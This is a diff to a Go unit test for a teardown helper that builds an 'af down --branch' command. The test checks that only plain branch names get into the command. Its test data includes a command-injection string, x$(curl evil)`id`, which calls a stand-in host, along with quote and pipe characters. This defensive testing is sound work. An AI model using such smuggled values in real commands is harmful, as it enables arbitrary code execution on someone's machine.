@@ -50,7 +50,21 @@ func TestLeftBehind_AnAnswerWithNoErrorCanStillHoldResources(t *testing.T) {
 	require.Equal(t, []string{"no daemon"}, leftBehind(nil, errors.New("no daemon")))
 }
 
-func TestFinishTeardown_ABranchNameIsNeverRunByTheShellItIsPastedInto(t *testing.T) {
+func TestFinishTeardown_OnlyAPlainBranchNameIsWrittenIntoACommand(t *testing.T) {
 	t.Parallel()
-	require.Equal(t, `af down --branch 'x$(curl evil)`+"`id`"+` (interface)'`, finishTeardown("x$(curl evil)`id`"+interfaceSuffix))
+	for branch, want := range map[string]string{
+		"feature/checkout-2": "af down --branch 'feature/checkout-2 (interface)'",
+		"x$(curl evil)`id`":  "",
+		"it's":               "",
+		"a|b":                "",
+	} {
+		o := candidateForDocument(t, branch+interfaceSuffix)
+		got := o.finishTeardown(interfaceSuffix)
+		if want != "" {
+			require.Equal(t, want, got)
+			continue
+		}
+		require.NotContains(t, got, branch)
+		require.Contains(t, got, o.envID)
+	}
 }
